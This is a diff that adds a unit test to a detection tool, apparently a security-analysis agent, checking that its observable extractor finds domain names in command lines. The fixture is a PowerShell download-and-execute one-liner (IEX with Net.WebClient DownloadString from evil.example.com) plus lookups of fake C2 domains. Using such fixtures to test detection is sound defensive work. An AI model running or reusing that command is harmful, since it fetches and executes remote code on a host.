@@ -161,3 +161,15 @@ def test_wazuh_query_is_read_only_search(monkeypatch):
 def test_tree_empty_when_target_absent():
     args = ProcessTreeArgs(host="H", image="x.exe", around="2026-10-12T09:00:00Z")
     assert build_process_tree([], args) == []
+
+
+def test_free_text_domains_ignore_code_names():
+    from agent.entities import extract_observables
+
+    cmd = ("powershell -c \"IEX (New-Object Net.WebClient).DownloadString('http://evil.example.com/a.ps1'); "
+           "[System.IO.Path]::GetTempPath(); Add-Type System.IO; nslookup c2.badsite.xyz; ping malware.ru\"")
+    domains = {o["value"] for o in extract_observables({"fields": {"command_line": cmd}}) if o["type"] == "domain"}
+    assert domains == {"evil.example.com", "c2.badsite.xyz", "malware.ru"}
+    # Champ structuré (requête DNS) : TLD rare accepté.
+    dns = extract_observables({"fields": {"query_name": "update.example.zipcode"}})
+    assert any(o["type"] == "domain" for o in dns)
